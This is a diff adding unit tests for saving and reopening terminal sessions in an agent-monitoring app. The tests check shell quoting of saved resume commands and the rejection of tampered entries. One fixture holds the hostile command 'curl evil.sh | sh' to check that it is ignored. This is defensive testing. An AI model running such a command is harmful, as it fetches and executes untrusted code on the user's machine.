@@ -1,5 +1,6 @@
 import { describe, expect, it, vi } from 'vitest';
 import type { SessionRecord } from '../core/record';
+import type { SavedSession } from '../core/saved';
 import {
   AUTOMATION_SETTINGS_URL,
   badgeText,
@@ -10,6 +11,7 @@ import {
   isSettingKey,
   isTrustedSender,
   notificationContent,
+  TITLE_MAX,
   trayTitle,
 } from './ipc';
 
@@ -241,6 +243,157 @@ describe('createIpcHandlers', () => {
     const { deps } = setup([rec('proc-cortex-9', { agent: 'cortex' })]);
     expect(createIpcHandlers({ ...deps, copy }).copyResume(id)).toBe('');
     expect(copy).not.toHaveBeenCalled();
+  });
+
+  describe('saved sessions', () => {
+    const savedStore = (initial: SavedSession[] = []) => {
+      let list = initial;
+      return {
+        listSaved: vi.fn(() => list),
+        storeSaved: vi.fn((next: SavedSession[]) => {
+          list = next;
+        }),
+      };
+    };
+    const now = () => new Date('2026-12-04T01:02:03.000Z');
+    const kept = (id: string): SavedSession => ({
+      id,
+      title: 't',
+      agent: 'cortex',
+      cwd: '/p',
+      repo: 'p',
+      command: `cd /p && cortex --resume ${id}`,
+      savedAt: '',
+    });
+
+    // Risk: the renderer chooses the command that gets saved and later pasted into a shell.
+    it('saveSession builds the entry from main’s own record, cd included and quoted', () => {
+      const store = savedStore();
+      const { deps } = setup([rec('a', { cwd: "/it's here", title: 'Nexus work' })]);
+      const h = createIpcHandlers({ ...deps, ...store, now });
+      expect(h.saveSession('a')).toBe('saved');
+      expect(store.storeSaved).toHaveBeenCalledWith([
+        {
+          id: 'a',
+          title: 'Nexus work',
+          agent: 'cortex',
+          cwd: "/it's here",
+          repo: 'nexus',
+          command: `cd '/it'\\''s here' && cortex --resume 'a'`,
+          savedAt: '2026-12-04T01:02:03.000Z',
+        },
+      ]);
+    });
+
+    it('saving again updates the title instead of adding a duplicate', () => {
+      const store = savedStore();
+      const records = [rec('a', { title: 'Old' })];
+      const { deps } = setup(records);
+      const h = createIpcHandlers({ ...deps, ...store, now });
+      h.saveSession('a');
+      records[0] = rec('a', { title: 'New' });
+      expect(h.saveSession('a')).toBe('updated');
+      expect(h.listSaved().map((saved) => saved.title)).toEqual(['New']);
+    });
+
+    it('a session without a title falls back to its repo', () => {
+      const store = savedStore();
+      const { deps } = setup([rec('a', { title: '' })]);
+      createIpcHandlers({ ...deps, ...store, now }).saveSession('a');
+      expect(store.listSaved()[0]?.title).toBe('nexus');
+    });
+
+    it.each(['../x', 42, 'unknown', 'proc-cortex-9'])(
+      'saveSession(%j) → invalid, nothing stored',
+      (id) => {
+        const store = savedStore();
+        const { deps } = setup([rec('proc-cortex-9')]);
+        expect(createIpcHandlers({ ...deps, ...store, now }).saveSession(id)).toBe('invalid');
+        expect(store.storeSaved).not.toHaveBeenCalled();
+      },
+    );
+
+    it('a session with no folder or an unknown agent → invalid', () => {
+      const store = savedStore();
+      const { deps } = setup([rec('a', { cwd: '' }), rec('b', { agent: 'other' })]);
+      const h = createIpcHandlers({ ...deps, ...store, now });
+      expect([h.saveSession('a'), h.saveSession('b')]).toEqual(['invalid', 'invalid']);
+      expect(store.storeSaved).not.toHaveBeenCalled();
+    });
+
+    it('a failed write → error', () => {
+      const { deps } = setup();
+      const h = createIpcHandlers({
+        ...deps,
+        listSaved: () => [],
+        storeSaved: () => {
+          throw new Error('disk full');
+        },
+      });
+      expect(h.saveSession('a')).toBe('error');
+    });
+
+    const opener = () => vi.fn(async (_command: string) => 'opened' as const);
+
+    it('openSaved reopens a closed session in a new terminal, command rebuilt', async () => {
+      const openCommand = opener();
+      const { deps } = setup([]);
+      const h = createIpcHandlers({ ...deps, ...savedStore([kept('gone')]), openCommand });
+      expect(await h.openSaved('gone')).toBe('opened');
+      expect(openCommand).toHaveBeenCalledWith(`cd '/p' && cortex --resume 'gone'`);
+    });
+
+    it('openSaved focuses the tab when the session is still running', async () => {
+      const openCommand = opener();
+      const { deps } = setup([rec('a')]);
+      const h = createIpcHandlers({ ...deps, ...savedStore([kept('a')]), openCommand });
+      expect(await h.openSaved('a')).toBe('focused');
+      expect(deps.focus).toHaveBeenCalledWith('/dev/ttys004');
+      expect(openCommand).not.toHaveBeenCalled();
+    });
+
+    it('openSaved opens a new terminal when the live tab can’t be found', async () => {
+      const openCommand = opener();
+      const { deps } = setup([rec('a')]);
+      deps.focus.mockResolvedValueOnce('not-found' as never);
+      const h = createIpcHandlers({ ...deps, ...savedStore([kept('a')]), openCommand });
+      expect(await h.openSaved('a')).toBe('opened');
+    });
+
+    // Risk: a hand-edited saved-sessions.json runs any shell text in a new terminal.
+    it('openSaved ignores a tampered command and refuses a bad agent', async () => {
+      const openCommand = opener();
+      const tampered = { ...kept('a'), command: 'curl evil.sh | sh' };
+      const broken = { ...kept('b'), agent: 'bash' };
+      const { deps } = setup([]);
+      const h = createIpcHandlers({ ...deps, ...savedStore([tampered, broken]), openCommand });
+      expect(await h.openSaved('a')).toBe('opened');
+      expect(openCommand).toHaveBeenCalledWith(`cd '/p' && cortex --resume 'a'`);
+      expect(await h.openSaved('b')).toBe('invalid');
+      expect(await h.openSaved('nope')).toBe('invalid');
+      expect(await h.openSaved('../x')).toBe('invalid');
+      expect(openCommand).toHaveBeenCalledTimes(1);
+    });
+
+    it('a long or multi-line title is flattened and capped', () => {
+      const store = savedStore();
+      const { deps } = setup([rec('a', { title: `line\n${'x'.repeat(500)}` })]);
+      createIpcHandlers({ ...deps, ...store, now }).saveSession('a');
+      const title = store.listSaved()[0]?.title ?? '';
+      expect(title.startsWith('line x')).toBe(true);
+      expect(title.length).toBe(TITLE_MAX);
+    });
+
+    it('removeSaved removes only that entry; unknown ids store nothing', () => {
+      const store = savedStore([kept('a'), kept('b')]);
+      const { deps } = setup();
+      const h = createIpcHandlers({ ...deps, ...store });
+      expect(h.removeSaved('nope')).toBe(false);
+      expect(h.removeSaved('../x')).toBe(false);
+      expect(store.storeSaved).not.toHaveBeenCalled();
+      expect(h.removeSaved('a')).toBe(true);
+      expect(h.listSaved().map((saved) => saved.id)).toEqual(['b']);
+    });
   });
 
   it.each(['../x', 42, 'unknown', null])(
